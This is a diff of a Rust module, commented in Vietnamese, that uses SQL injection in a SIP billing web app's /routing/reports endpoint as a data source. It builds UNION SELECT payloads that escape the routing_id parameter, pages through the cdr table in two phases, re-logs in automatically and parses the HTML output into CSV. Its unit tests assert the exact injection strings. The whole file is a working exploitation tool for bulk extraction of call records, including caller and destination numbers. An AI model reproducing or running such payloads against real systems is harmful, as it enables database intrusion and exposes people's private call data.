@@ -1,15 +1,20 @@
 //! Collector CDR qua SQLi (nguồn phụ, tạm thời — xem INTEGRATION.md + PHAN-TICH-HIEU-NANG.md).
-//! Port engine keyset v1.2 của sipbilling_poc.py (`build_payload_keyset` + `extract`).
+//! Port engine keyset v1.2 của sipbilling_poc.py, nâng thành **two-phase + chặn cửa sổ (A)**:
 //!
-//! Mỗi lần kéo là MỘT cửa sổ ngày `[from, to]` cho MỘT tài khoản, đi keyset đổ xuống:
-//!   - **Cận trên một phía** trong SQL (`start_stamp < upper` trang đầu, rồi `<= cursor`),
-//!     ORDER BY start_stamp DESC. KHÔNG đưa cận dưới (`>=`) vào SQL — đẩy range 2 phía vào SQL làm
-//!     planner bỏ index một phía (đo được >90s). Cận dưới lọc **client-side**.
-//!   - **Con trỏ inclusive `<=` + dedupe theo giây biên** (`overlap_seen`): cuộc gọi cùng một giây ở
-//!     ranh giới trang không mất, không lặp; RAM O(số dòng trong 1 giây), không O(tổng).
-//!   - **Dò thêm 1 dòng** (`LIMIT chunk+1`) để biết còn trang sau mà không cần trang rỗng cuối.
-//!   - **Adaptive chunk**: 5xx → giảm 0.6× rồi thử lại đúng trang; một giây quá dày → tăng 4× (tối đa
-//!     3 lần) rồi báo lỗi thay vì bỏ dòng.
+//! Mỗi lần kéo là MỘT cửa sổ ngày `[from, to]` cho MỘT tài khoản, qua HAI pha:
+//!
+//!   **Pha 1 — quét khóa mỏng (keyset).** Chỉ lấy `id + start_stamp` (`REC_KEY`), không JOIN account.
+//!     - **Chặn hai đầu trong SQL**: `start_stamp >= '{from} 00:00:00'` (cận dưới A) + con trỏ keyset
+//!       (`< upper` trang đầu, rồi `<= cursor`), ORDER BY start_stamp DESC. Cận dưới (A) khiến truy vấn
+//!       **dừng trong đúng cửa sổ**, không quét ngược cả lịch sử khi account thưa (nguyên nhân treo 120s).
+//!     - **Con trỏ inclusive `<=` + dedupe theo `id` ở giây biên** (`overlap_seen`): cuộc cùng một giây ở
+//!       ranh giới trang không mất, không lặp; RAM O(số dòng trong 1 giây).
+//!     - **Dò thêm 1 dòng** (`LIMIT chunk+1`) để biết còn trang sau. Khóa mỏng nên trang lớn (`KEY_CHUNK`):
+//!       ít vòng request, né trần bộ nhớ/output của app billing (trần này do cột rộng, không do số dòng).
+//!     - **Adaptive chunk**: 5xx → giảm 0.6× thử lại đúng trang; một giây quá dày → tăng 4× rồi báo lỗi.
+//!
+//!   **Pha 2 — lấy đủ cột (`REC_FULL`) theo `d.id IN (...)`.** Tra theo khóa chính, không quét/không
+//!     ORDER BY; chia lô `FETCH_BATCH` để không chạm trần cột-rộng. Số dòng thật = đúng số khóa pha 1.
 //!
 //! Layout `dup` (rec ở cột 1 và cột 9) — luôn render được; parser lấy một bản/ô (bỏ ô lặp liền kề).
 //! Xuất CSV với header mà `ingest::alias` nhận (kèm `account_id` để segment nhiều account ingest đúng);
@@ -23,38 +28,69 @@ use std::time::Duration;
 
 pub const MIN_CHUNK: usize = 2000;
 pub const DEFAULT_CHUNK: usize = 25000;
-// Layout `dup` nặng gấp đôi `single`; 50k chết bộ nhớ app (đo v1.1), 40k đo được ~2.6s -> trần an toàn.
+// Layout `dup` nặng gấp đôi `single`; 50k dòng cột-rộng chết bộ nhớ app (đo v1.1), 40k ~2.6s -> trần.
 pub const MAX_CHUNK: usize = 40000;
+// Pha 1 chỉ 2 cột mỏng -> trang lớn hơn nhiều để ít vòng; trần grow riêng.
+const KEY_CHUNK: usize = 50_000;
+const KEY_MAX: usize = 100_000;
+// Pha 2 cột rộng: số id mỗi lô, giữ dưới trần cột-rộng.
+const FETCH_BATCH: usize = 5_000;
 const MAX_RELOGIN: u32 = 6;
 
-/// Bản ghi CONCAT 14 trường = `_rec_expr(full=True)` của POC.
+/// Bản ghi CONCAT 14 trường = `_rec_expr(full=True)` của POC (pha 2).
 const REC_FULL: &str = "CONCAT('r',d.id,0x7c,COALESCE(a.name,''),0x7c,d.caller_id_number,0x7c,\
 d.destination_number,0x7c,IF(d.outbound=1,'Outbound','Inbound'),0x7c,d.start_stamp,0x7c,\
 d.answer_stamp,0x7c,d.end_stamp,0x7c,d.duration,0x7c,d.billsec,0x7c,d.hangup_cause,0x7c,d.result,\
 0x7c,COALESCE(a.did_ani,''),0x7c,COALESCE(d.gateway,''))";
 
-/// Payload keyset một phía (layout dup). `cursor=None` -> không cận trên (trang đầu khi upper rỗng).
-pub fn build_payload_keyset(
+/// Khóa mỏng `id|start_stamp` (pha 1) — đủ để keyset + tra pha 2, không cần JOIN account.
+const REC_KEY: &str = "CONCAT('r',d.id,0x7c,d.start_stamp)";
+
+/// Vỏ injection layout `dup`: rec ở cột 1 và cột 9, 7 cột giữa NULL.
+fn wrap_dup(routing_id: &str, inner: &str) -> String {
+    format!("{routing_id}' AND 1=2 UNION SELECT rec,NULL,NULL,NULL,NULL,NULL,NULL,NULL,rec FROM ({inner}) t -- ")
+}
+
+/// Payload PHA 1: keyset khóa mỏng, **chặn hai đầu** (`>= from` và `< / <= cursor`). `cursor=None` ->
+/// chỉ có cận dưới (hiếm dùng; trang đầu luôn có cận trên = to+1).
+pub fn build_key_payload(
     routing_id: &str,
     account_ids: &str,
+    from: &str,
     cursor: Option<&str>,
     inclusive: bool,
     limit: usize,
 ) -> String {
-    let mut cond = format!("d.account_id IN ({account_ids})");
+    let mut cond = format!("d.account_id IN ({account_ids}) AND d.start_stamp >= '{from} 00:00:00'");
     if let Some(c) = cursor {
         let op = if inclusive { "<=" } else { "<" };
         cond.push_str(&format!(" AND d.start_stamp {op} '{c}'"));
     }
     let inner = format!(
-        "SELECT {REC_FULL} AS rec FROM cdr d LEFT JOIN account a ON a.id=d.account_id \
-         WHERE {cond} ORDER BY d.start_stamp DESC LIMIT {limit}"
+        "SELECT {REC_KEY} AS rec FROM cdr d WHERE {cond} ORDER BY d.start_stamp DESC LIMIT {limit}"
     );
-    // layout dup: rec ở cột 1 và cột 9, 7 cột giữa NULL.
-    format!("{routing_id}' AND 1=2 UNION SELECT rec,NULL,NULL,NULL,NULL,NULL,NULL,NULL,rec FROM ({inner}) t -- ")
+    wrap_dup(routing_id, &inner)
 }
 
-/// Một dòng thô tách từ bản ghi 14 trường (chưa map sang tên cột của ingest).
+/// Payload PHA 2: lấy đủ cột theo khóa chính `d.id IN (...)` (không quét, không ORDER BY).
+pub fn build_fetch_payload(routing_id: &str, ids: &[&str]) -> String {
+    let list = ids.join(",");
+    let n = ids.len().max(1);
+    let inner = format!(
+        "SELECT {REC_FULL} AS rec FROM cdr d LEFT JOIN account a ON a.id=d.account_id \
+         WHERE d.id IN ({list}) LIMIT {n}"
+    );
+    wrap_dup(routing_id, &inner)
+}
+
+/// Khóa mỏng pha 1.
+#[derive(Clone, Debug, PartialEq)]
+struct Key {
+    id: String,
+    start: String,
+}
+
+/// Một dòng thô tách từ bản ghi 14 trường (pha 2; chưa map sang tên cột của ingest).
 #[derive(Clone, Debug, PartialEq)]
 pub struct RawRow {
     pub id: String,
@@ -71,30 +107,6 @@ pub struct RawRow {
     pub result: String,
     pub ani: String,
     pub gateway: String,
-}
-
-impl RawRow {
-    /// Định danh trọn dòng (= `_rkey` của POC): dùng dedupe ở giây biên khi d.id không phân biệt được.
-    fn key(&self) -> String {
-        [
-            &self.id,
-            &self.account,
-            &self.caller,
-            &self.destination,
-            &self.direction,
-            &self.start_time,
-            &self.answer_time,
-            &self.end_time,
-            &self.duration,
-            &self.billsec,
-            &self.hangup_cause,
-            &self.result,
-            &self.ani,
-            &self.gateway,
-        ]
-        .map(String::as_str)
-        .join("\u{1f}")
-    }
 }
 
 static TD: LazyLock<Regex> =
@@ -153,9 +165,9 @@ fn clean(td_inner: &str) -> String {
         .to_string()
 }
 
-/// = parse_rows(full): quét mọi `<td>` một lượt, chỉ làm sạch ô "trông giống record"; bỏ ô lặp liền kề
-/// (layout dup render record hai lần trong một hàng).
-pub fn parse_rows(body: &str) -> Vec<RawRow> {
+/// Quét mọi `<td>` một lượt, chỉ nhận ô "trông giống record" (`r…|…`); bỏ ô lặp liền kề (layout dup).
+/// `min_parts` = số trường tối thiểu; `emit` dựng bản ghi từ các phần đã tách.
+fn scan_records<T>(body: &str, min_parts: usize, mut emit: impl FnMut(&[&str]) -> Option<T>) -> Vec<T> {
     let mut out = Vec::new();
     let mut last_cell: Option<String> = None;
     for cap in TD.captures_iter(body) {
@@ -171,27 +183,50 @@ pub fn parse_rows(body: &str) -> Vec<RawRow> {
             continue;
         }
         last_cell = Some(cell.clone());
-        let parts: Vec<&str> = cell[1..].split('|').collect();
-        if parts.len() >= 14 {
-            out.push(RawRow {
-                id: parts[0].into(),
-                account: parts[1].into(),
-                caller: parts[2].into(),
-                destination: parts[3].into(),
-                direction: parts[4].into(),
-                start_time: parts[5].into(),
-                answer_time: parts[6].into(),
-                end_time: parts[7].into(),
-                duration: parts[8].into(),
-                billsec: parts[9].into(),
-                hangup_cause: parts[10].into(),
-                result: parts[11].into(),
-                ani: parts[12].into(),
-                gateway: parts[13].into(),
-            });
+        let parts: Vec<&str> = cell[1..].splitn(min_parts.max(1), '|').collect();
+        if parts.len() >= min_parts {
+            if let Some(v) = emit(&parts) {
+                out.push(v);
+            }
         }
     }
     out
+}
+
+/// PHA 1: tách khóa `id|start_stamp` (splitn 2 nên start giữ nguyên nếu chứa khoảng trắng).
+fn parse_keys(body: &str) -> Vec<Key> {
+    scan_records(body, 2, |p| {
+        let id = p[0].to_string();
+        if id.is_empty() {
+            return None;
+        }
+        Some(Key {
+            id,
+            start: p[1].to_string(),
+        })
+    })
+}
+
+/// PHA 2: tách bản ghi 14 trường. `splitn(14)` nên trường cuối (gateway) giữ nguyên dù chứa `|`.
+pub fn parse_rows(body: &str) -> Vec<RawRow> {
+    scan_records(body, 14, |p| {
+        Some(RawRow {
+            id: p[0].into(),
+            account: p[1].into(),
+            caller: p[2].into(),
+            destination: p[3].into(),
+            direction: p[4].into(),
+            start_time: p[5].into(),
+            answer_time: p[6].into(),
+            end_time: p[7].into(),
+            duration: p[8].into(),
+            billsec: p[9].into(),
+            hangup_cause: p[10].into(),
+            result: p[11].into(),
+            ani: p[12].into(),
+            gateway: p[13].into(),
+        })
+    })
 }
 
 /// FreeSWITCH hangup_cause -> SIP code (= HANGUP_STATUS v1.2); không biết thì giữ `fallback` (d.result).
@@ -264,31 +299,34 @@ enum Step {
     Retry,
 }
 
-/// Máy phân trang keyset cho một cửa sổ `[from, to]`. Tách khỏi I/O: `next_request` cấp payload, `feed`
-/// nạp HTML trả về. Test tiêm dữ liệu giả; production nối `MptClient` (bất đồng bộ) dùng chung engine.
-struct WindowPager {
+/// Máy phân trang keyset PHA 1 cho cửa sổ `[from, to]`. Tách khỏi I/O: `next_request` cấp payload,
+/// `feed` nạp HTML trả về. Test tiêm dữ liệu giả; production nối `MptClient` dùng chung engine.
+struct KeyPager {
     routing_id: String,
     account_ids: String,
-    lower: String,           // "{from} 00:00:00": cận dưới, lọc client-side.
-    cursor: Option<String>,  // cận trên của trang kế (None = không cận).
+    from: String,            // "{from}" cho cận dưới trong payload.
+    lower: String,           // "{from} 00:00:00": cận dưới lọc client-side (belt-and-suspenders).
+    cursor: Option<String>,  // cận trên của trang kế (None = chỉ cận dưới).
     inclusive: bool,         // false: start_stamp < cursor; true: <= cursor.
     chunk: usize,
+    max_chunk: usize,
     overlap_ts: Option<String>,
-    overlap_seen: HashSet<String>,
-    rows: Vec<RawRow>,
+    overlap_seen: HashSet<String>, // id ở giây biên trang trước.
+    keys: Vec<Key>,
     done: bool,
     expect_more: bool,
     shrink: u32,
     stuck: u32,
 }
 
-impl WindowPager {
+impl KeyPager {
     fn new(
         routing_id: &str,
         account_ids: &str,
         from: &str,
         to: &str,
         chunk: usize,
+        max_chunk: usize,
     ) -> Result<Self, String> {
         if routing_id.is_empty() || !routing_id.bytes().all(|b| b.is_ascii_digit()) {
             return Err("routing_id phải toàn chữ số.".into());
@@ -309,16 +347,18 @@ impl WindowPager {
             return Err("Từ ngày phải trước hoặc bằng Đến ngày.".into());
         }
         let next = b.succ_opt().ok_or("Ngày tràn khỏi lịch.".to_string())?;
-        Ok(WindowPager {
+        Ok(KeyPager {
             routing_id: routing_id.into(),
             account_ids: account_ids.into(),
+            from: from.into(),
             lower: format!("{from} 00:00:00"),
             cursor: Some(format!("{} 00:00:00", next.format("%Y-%m-%d"))),
             inclusive: false,
             chunk: chunk.max(1),
+            max_chunk: max_chunk.max(MIN_CHUNK),
             overlap_ts: None,
             overlap_seen: HashSet::new(),
-            rows: Vec::new(),
+            keys: Vec::new(),
             done: false,
             expect_more: false,
             shrink: 0,
@@ -326,15 +366,16 @@ impl WindowPager {
         })
     }
 
-    /// Payload trang kế + `limit` (số dòng thật của trang, chưa kể dòng dò). None khi đã xong.
+    /// Payload trang kế + `limit` (số khóa thật của trang, chưa kể dòng dò). None khi đã xong.
     fn next_request(&self) -> Option<(String, usize)> {
         if self.done {
             return None;
         }
         let limit = self.chunk;
-        let payload = build_payload_keyset(
+        let payload = build_key_payload(
             &self.routing_id,
             &self.account_ids,
+            &self.from,
             self.cursor.as_deref(),
             self.inclusive,
             limit + 1, // dò thêm 1 dòng để biết còn trang sau.
@@ -358,9 +399,9 @@ impl WindowPager {
         }
         self.shrink = 0;
 
-        let fetched = parse_rows(body);
+        let fetched = parse_keys(body);
         if fetched.is_empty() {
-            if self.expect_more && !self.rows.is_empty() {
+            if self.expect_more && !self.keys.is_empty() {
                 return Err("Trang rỗng giữa chừng dù còn dòng (template/parser đổi?).".into());
             }
             self.done = true;
@@ -372,7 +413,7 @@ impl WindowPager {
 
         let next_cursor = raw
             .iter()
-            .map(|r| r.start_time.as_str())
+            .map(|r| r.start.as_str())
             .filter(|s| !s.is_empty())
             .min()
             .map(str::to_string);
@@ -383,22 +424,18 @@ impl WindowPager {
 
         let mut next_overlap = HashSet::new();
         for r in raw {
-            let ts = r.start_time.as_str();
+            let ts = r.start.as_str();
             if ts.is_empty() || ts < self.lower.as_str() {
-                continue; // cận dưới: bỏ dòng trước cửa sổ (client-side).
+                continue; // cận dưới: bỏ dòng trước cửa sổ (client-side, dự phòng).
             }
-            let at_boundary = ts == next_cursor || self.overlap_ts.as_deref() == Some(ts);
-            let key = if at_boundary { Some(r.key()) } else { None };
             if ts == next_cursor {
-                // Nhớ MỌI dòng ở giây biên (kể cả dòng sắp bị bỏ), để trang sau không phát lại.
-                next_overlap.insert(key.clone().unwrap());
+                // Nhớ MỌI id ở giây biên, để trang sau không phát lại.
+                next_overlap.insert(r.id.clone());
             }
-            if self.overlap_ts.as_deref() == Some(ts)
-                && key.as_ref().is_some_and(|k| self.overlap_seen.contains(k))
-            {
+            if self.overlap_ts.as_deref() == Some(ts) && self.overlap_seen.contains(&r.id) {
                 continue; // đã phát ở trang trước.
             }
-            self.rows.push(r.clone());
+            self.keys.push(r.clone());
         }
         self.overlap_ts = Some(next_cursor.clone());
         self.overlap_seen = next_overlap;
@@ -414,8 +451,8 @@ impl WindowPager {
         if Some(next_cursor.as_str()) == self.cursor.as_deref() && self.inclusive {
             // Cả trang nằm trong đúng một giây: nhiều cuộc cùng start_stamp hơn chunk. Tăng rồi báo lỗi.
             self.stuck += 1;
-            if self.stuck <= 3 && self.chunk < MAX_CHUNK {
-                self.chunk = MAX_CHUNK.min((self.chunk * 4).max(self.chunk + 2000));
+            if self.stuck <= 3 && self.chunk < self.max_chunk {
+                self.chunk = self.max_chunk.min((self.chunk * 4).max(self.chunk + 2000));
                 return Ok(Step::Retry);
             }
             return Err(format!(
@@ -429,13 +466,71 @@ impl WindowPager {
         Ok(Step::More)
     }
 
-    fn finish(self) -> Vec<RawRow> {
-        self.rows
+    fn finish(self) -> Vec<Key> {
+        self.keys
     }
 }
 
+/// PHA 2 (production): lấy đủ cột cho danh sách `ids` theo lô qua `MptClient`; tự đăng nhập lại khi 302,
+/// giảm lô khi 5xx. Thứ tự dòng không quan trọng (ingest tự xếp).
+async fn fetch_rows_by_ids(
+    client: &mut MptClient,
+    routing_id: &str,
+    ids: &[String],
+    delay_ms: u64,
+) -> Result<Vec<RawRow>, String> {
+    let mut rows = Vec::with_capacity(ids.len());
+    let mut batch = FETCH_BATCH;
+    let mut i = 0;
+    let mut relogins = 0;
+    let mut page = 0;
+    while i < ids.len() {
+        let end = (i + batch.min(MAX_CHUNK)).min(ids.len()); // trần cứng dòng cột-rộng.
+        let slice: Vec<&str> = ids[i..end]
+            .iter()
+            .map(String::as_str)
+            .filter(|s| s.bytes().all(|b| b.is_ascii_digit()))
+            .collect();
+        if slice.is_empty() {
+            i = end;
+            continue;
+        }
+        let payload = build_fetch_payload(routing_id, &slice);
+        let tp = std::time::Instant::now();
+        let (code, body) = client.post_report(&payload).await?;
+        page += 1;
+        eprintln!(
+            "[sqli] lấy#{page} id={} code={code} bytes={} t={:.2}s",
+            slice.len(),
+            body.len(),
+            tp.elapsed().as_secs_f64()
+        );
+        if code == 302 {
+            relogins += 1;
+            if relogins > MAX_RELOGIN {
+                return Err("Quá nhiều lần chuyển hướng 302 khi lấy đủ cột.".into());
+            }
+            client.login(true).await?;
+            continue; // thử lại đúng lô.
+        }
+        if code != 200 {
+            if batch > MIN_CHUNK {
+                batch = MIN_CHUNK.max((batch as f64 * 0.6) as usize);
+                continue; // giảm lô, giữ nguyên vị trí.
+            }
+            return Err(format!("/routing/reports (lấy đủ cột) trả HTTP {code}."));
+        }
+        rows.extend(parse_rows(&body));
+        i = end;
+        if i < ids.len() && delay_ms > 0 {
+            tokio::time::sleep(Duration::from_millis(delay_ms)).await;
+        }
+    }
+    Ok(rows)
+}
+
 /// Production: kéo cả cửa sổ `[from, to]` cho MỘT tài khoản qua `MptClient`, trả CSV đã chuẩn hóa.
-/// Tuần tự, nghỉ `delay_ms` giữa các trang; tự đăng nhập lại khi gặp 302.
+/// Pha 1 quét khóa (keyset, chặn cửa sổ) → Pha 2 lấy đủ cột theo id. Nghỉ `delay_ms` giữa các request.
 pub async fn collect_window_csv(
     client: &mut MptClient,
     routing_id: &str,
@@ -445,21 +540,32 @@ pub async fn collect_window_csv(
     chunk: usize,
     delay_ms: u64,
 ) -> Result<Vec<u8>, String> {
-    let mut pager = WindowPager::new(
-        routing_id,
-        account_id,
-        from,
-        to,
-        chunk.clamp(MIN_CHUNK, MAX_CHUNK),
-    )?;
+    let key_chunk = chunk.max(KEY_CHUNK).min(KEY_MAX);
+    let mut pager = KeyPager::new(routing_id, account_id, from, to, key_chunk, KEY_MAX)?;
+    let t0 = std::time::Instant::now();
+    let tl = std::time::Instant::now();
     client.login(false).await?;
+    eprintln!(
+        "[sqli] acc={account_id} routing={routing_id} {from}->{to} đăng nhập xong t={:.2}s",
+        tl.elapsed().as_secs_f64()
+    );
+
+    // --- Pha 1: quét khóa mỏng trong cửa sổ.
     let mut relogins = 0;
+    let mut page = 0;
     while let Some((payload, limit)) = pager.next_request() {
+        let tp = std::time::Instant::now();
         let (code, body) = client.post_report(&payload).await?;
+        page += 1;
+        eprintln!(
+            "[sqli] acc={account_id} khóa#{page} limit={limit} code={code} bytes={} t={:.2}s",
+            body.len(),
+            tp.elapsed().as_secs_f64()
+        );
         if code == 302 {
             relogins += 1;
             if relogins > MAX_RELOGIN {
-                return Err("Quá nhiều lần chuyển hướng 302 khi gọi /routing/reports.".into());
+                return Err("Quá nhiều lần chuyển hướng 302 khi quét khóa.".into());
             }
             client.login(true).await?;
             continue; // thử lại đúng trang.
@@ -468,35 +574,65 @@ pub async fn collect_window_csv(
             tokio::time::sleep(Duration::from_millis(delay_ms)).await;
         }
     }
-    Ok(rows_to_csv(account_id.trim(), &pager.finish()))
+    let ids: Vec<String> = pager.finish().into_iter().map(|k| k.id).collect();
+    eprintln!(
+        "[sqli] acc={account_id} pha1 xong {} khóa, {page} trang, t={:.2}s",
+        ids.len(),
+        t0.elapsed().as_secs_f64()
+    );
+
+    // --- Pha 2: lấy đủ cột theo id.
+    let rows = if ids.is_empty() {
+        Vec::new()
+    } else {
+        fetch_rows_by_ids(client, routing_id, &ids, delay_ms).await?
+    };
+    eprintln!(
+        "[sqli] acc={account_id} XONG {} dòng tổng t={:.2}s",
+        rows.len(),
+        t0.elapsed().as_secs_f64()
+    );
+    Ok(rows_to_csv(account_id.trim(), &rows))
 }
 
 #[cfg(test)]
 mod tests {
     use super::*;
 
-    /// Lái WindowPager bằng fetcher đồng bộ (test tiêm dữ liệu giả thay mạng).
+    /// Lái two-phase bằng fetcher đồng bộ (test tiêm dữ liệu giả thay mạng): pha 1 keyset -> pha 2 id.
     fn collect_sync<F>(
         routing: &str,
         accts: &str,
         from: &str,
         to: &str,
         chunk: usize,
+        max_chunk: usize,
         mut fetch: F,
     ) -> Result<Vec<RawRow>, String>
     where
         F: FnMut(&str) -> (u16, String),
     {
-        let mut p = WindowPager::new(routing, accts, from, to, chunk)?;
+        let mut p = KeyPager::new(routing, accts, from, to, chunk, max_chunk)?;
         while let Some((payload, limit)) = p.next_request() {
             let (code, body) = fetch(&payload);
             p.feed(limit, code, &body)?;
         }
-        Ok(p.finish())
+        let ids: Vec<String> = p.finish().into_iter().map(|k| k.id).collect();
+        let mut rows = Vec::new();
+        for batch in ids.chunks(FETCH_BATCH) {
+            let slice: Vec<&str> = batch.iter().map(String::as_str).collect();
+            let payload = build_fetch_payload(routing, &slice);
+            let (_code, body) = fetch(&payload);
+            rows.extend(parse_rows(&body));
+        }
+        Ok(rows)
     }
 
-    fn rec(id: usize, ts: &str) -> String {
+    fn fullrec(id: usize, ts: &str) -> String {
         format!("r{id}|A|c{id}|d{id}|Outbound|{ts}|||1|1|NORMAL_CLEARING|200||g")
+    }
+    fn keyrec(id: usize, ts: &str) -> String {
+        format!("r{id}|{ts}")
     }
     fn tbody(recs: &[String]) -> String {
         // layout dup: record hai lần/hàng (cột 1 và cột 9) để test parser bỏ ô lặp.
@@ -507,25 +643,44 @@ mod tests {
         format!("<table><tbody>{trs}</tbody></table>")
     }
 
-    /// DB giả: phục vụ keyset theo cursor/op/limit đọc từ payload (một phía, DESC).
+    /// DB giả: pha 1 phục vụ keyset khóa mỏng (đọc cursor + cận dưới + limit); pha 2 phục vụ `d.id IN`.
     struct MockDb {
         rows: Vec<(String, usize)>, // (start_stamp, id)
     }
     impl MockDb {
+        fn field<'a>(payload: &'a str, pat: &str) -> Option<String> {
+            payload
+                .split_once(pat)
+                .map(|(_, t)| t.split('\'').next().unwrap_or("").to_string())
+        }
         fn serve(&self, payload: &str) -> (u16, String) {
+            if let Some((_, after)) = payload.split_once("d.id IN (") {
+                // Pha 2: lấy đủ cột cho các id.
+                let list = after.split(')').next().unwrap_or("");
+                let want: HashSet<usize> =
+                    list.split(',').filter_map(|s| s.trim().parse().ok()).collect();
+                let recs: Vec<String> = self
+                    .rows
+                    .iter()
+                    .filter(|(_, id)| want.contains(id))
+                    .map(|(ts, id)| fullrec(*id, ts))
+                    .collect();
+                return (200, tbody(&recs));
+            }
+            // Pha 1: keyset khóa mỏng.
             let limit: usize = payload
                 .rsplit_once("LIMIT ")
                 .and_then(|(_, t)| t.split(|c: char| !c.is_ascii_digit()).next())
                 .and_then(|n| n.parse().ok())
                 .unwrap_or(0);
-            let cursor = payload
-                .split_once("d.start_stamp <= '")
-                .map(|(_, t)| ("<=", t))
-                .or_else(|| payload.split_once("d.start_stamp < '").map(|(_, t)| ("<", t)))
-                .map(|(op, t)| (op, t.split('\'').next().unwrap_or("").to_string()));
+            let lower = Self::field(payload, "d.start_stamp >= '");
+            let cursor = Self::field(payload, "d.start_stamp <= '")
+                .map(|c| ("<=", c))
+                .or_else(|| Self::field(payload, "d.start_stamp < '").map(|c| ("<", c)));
             let mut rows: Vec<&(String, usize)> = self
                 .rows
                 .iter()
+                .filter(|(ts, _)| lower.as_deref().map_or(true, |lo| ts.as_str() >= lo))
                 .filter(|(ts, _)| match &cursor {
                     Some(("<=", c)) => ts <= c,
                     Some((_, c)) => ts < c,
@@ -534,37 +689,58 @@ mod tests {
                 .collect();
             rows.sort_by(|a, b| b.0.cmp(&a.0).then(b.1.cmp(&a.1))); // DESC xác định.
             rows.truncate(limit);
-            let recs: Vec<String> = rows.iter().map(|(ts, id)| rec(*id, ts)).collect();
+            let recs: Vec<String> = rows.iter().map(|(ts, id)| keyrec(*id, ts)).collect();
             (200, tbody(&recs))
         }
     }
 
     #[test]
-    fn payload_is_one_sided_keyset_no_lower_bound() {
-        let p = build_payload_keyset("6118", "154", Some("2026-12-12 00:00:00"), false, 25001);
+    fn key_payload_bounds_both_sides_and_is_thin() {
+        let p = build_key_payload("6118", "154", "2026-12-11", Some("2026-12-12 00:00:00"), false, 25001);
         assert!(p.starts_with("6118' AND 1=2 UNION SELECT rec,NULL,NULL,NULL,NULL,NULL,NULL,NULL,rec"));
         assert!(p.contains("d.account_id IN (154)"));
+        assert!(p.contains("d.start_stamp >= '2026-12-11 00:00:00'"), "PHẢI có cận dưới (A)");
         assert!(p.contains("d.start_stamp < '2026-12-12 00:00:00'"));
-        assert!(!p.contains(">="), "KHÔNG được đẩy cận dưới vào SQL");
+        assert!(p.contains("CONCAT('r',d.id,0x7c,d.start_stamp)"), "pha 1 là khóa mỏng");
+        assert!(!p.contains("LEFT JOIN account"), "pha 1 không JOIN account");
         assert!(p.contains("ORDER BY d.start_stamp DESC LIMIT 25001"));
-        let inc = build_payload_keyset("6118", "154", Some("2026-12-11 10:00:05"), true, 10);
+        let inc = build_key_payload("6118", "154", "2026-12-11", Some("2026-12-11 10:00:05"), true, 10);
         assert!(inc.contains("d.start_stamp <= '2026-12-11 10:00:05'"));
     }
 
     #[test]
-    fn parse_dup_layout_counts_each_row_once() {
-        let body = tbody(&[rec(42, "2026-12-11 10:03:17"), rec(43, "2026-12-11 10:05:00")]);
+    fn fetch_payload_targets_primary_key() {
+        let f = build_fetch_payload("6118", &["10", "20", "30"]);
+        assert!(f.starts_with("6118' AND 1=2 UNION SELECT rec,NULL"));
+        assert!(f.contains("d.id IN (10,20,30)"));
+        assert!(f.contains("LEFT JOIN account a ON a.id=d.account_id"));
+        assert!(f.contains("d.caller_id_number"), "pha 2 lấy đủ cột (REC_FULL)");
+        assert!(!f.contains("ORDER BY"), "pha 2 tra khóa chính, không ORDER BY");
+    }
+
+    #[test]
+    fn parse_keys_reads_id_and_start() {
+        let body = tbody(&[keyrec(42, "2026-12-11 10:03:17"), keyrec(43, "2026-12-11 10:05:00")]);
+        let keys = parse_keys(&body);
+        assert_eq!(keys.len(), 2); // ô lặp (cột 9) bị bỏ.
+        assert_eq!(keys[0], Key { id: "42".into(), start: "2026-12-11 10:03:17".into() });
+        assert_eq!(keys[1].id, "43");
+    }
+
+    #[test]
+    fn parse_rows_dup_layout_counts_each_row_once() {
+        let body = tbody(&[fullrec(42, "2026-12-11 10:03:17"), fullrec(43, "2026-12-11 10:05:00")]);
         let rows = parse_rows(&body);
-        assert_eq!(rows.len(), 2); // ô lặp (cột 9) bị bỏ.
+        assert_eq!(rows.len(), 2);
         assert_eq!(rows[0].id, "42");
         assert_eq!(rows[0].caller, "c42");
         assert_eq!(rows[1].id, "43");
     }
 
     #[test]
-    fn keyset_boundary_tie_and_lower_bound_and_dense_grow() {
+    fn two_phase_boundary_tie_and_lower_bound() {
         // Trong ngày: 3 cuộc cùng giây 10:00:05 (tie biên), + 10:00:04, 10:00:03.
-        // Ngoài ngày (phải loại theo cận dưới): 2026-12-10 ...
+        // Ngoài ngày (phải loại theo cận dưới A): 2026-12-10 ...
         let db = MockDb {
             rows: vec![
                 ("2026-12-11 10:00:05".into(), 1),
@@ -577,39 +753,41 @@ mod tests {
             ],
         };
         // chunk=3 ép tách trang ngay tại giây biên (3 cuộc cùng giây) -> buộc dedupe + dense-grow.
-        let rows =
-            collect_sync("6118", "154", "2026-12-11", "2026-12-11", 3, |p| db.serve(p)).unwrap();
+        let rows = collect_sync("6118", "154", "2026-12-11", "2026-12-11", 3, MAX_CHUNK, |p| db.serve(p))
+            .unwrap();
         let mut ids: Vec<usize> = rows.iter().map(|r| r.id.parse().unwrap()).collect();
         ids.sort_unstable();
         assert_eq!(ids, vec![1, 2, 3, 4, 5], "đủ 5 dòng trong ngày, mỗi dòng đúng 1 lần, loại ngày trước");
+        // Pha 2 trả đủ cột (không chỉ khóa).
+        assert!(rows.iter().all(|r| r.caller == format!("c{}", r.id)));
     }
 
     #[test]
-    fn small_window_single_page() {
+    fn small_window_two_requests_total() {
         let db = MockDb {
             rows: (0..10)
                 .map(|i| (format!("2026-12-11 09:{:02}:00", i), i))
                 .collect(),
         };
         let mut calls = 0;
-        let rows = collect_sync("6118", "154", "2026-12-11", "2026-12-11", 25000, |p| {
+        let rows = collect_sync("6118", "154", "2026-12-11", "2026-12-11", 25000, MAX_CHUNK, |p| {
             calls += 1;
             db.serve(p)
         })
         .unwrap();
-        assert_eq!(calls, 1, "ngày nhỏ hơn chunk -> đúng 1 request");
+        assert_eq!(calls, 2, "1 request quét khóa + 1 request lấy đủ cột");
         assert_eq!(rows.len(), 10);
     }
 
     #[test]
     fn dense_second_beyond_max_errors() {
-        // Hơn MAX_CHUNK cuộc trong đúng một giây -> không tách được -> lỗi rõ (không bỏ dòng).
+        // Hơn max_chunk cuộc trong đúng một giây -> không tách được -> lỗi rõ (không bỏ dòng).
         let db = MockDb {
             rows: (0..(MAX_CHUNK + 50))
                 .map(|i| ("2026-12-11 10:00:00".into(), i))
                 .collect(),
         };
-        let err = collect_sync("6118", "154", "2026-12-11", "2026-12-11", MIN_CHUNK, |p| db.serve(p))
+        let err = collect_sync("6118", "154", "2026-12-11", "2026-12-11", MIN_CHUNK, MAX_CHUNK, |p| db.serve(p))
             .unwrap_err();
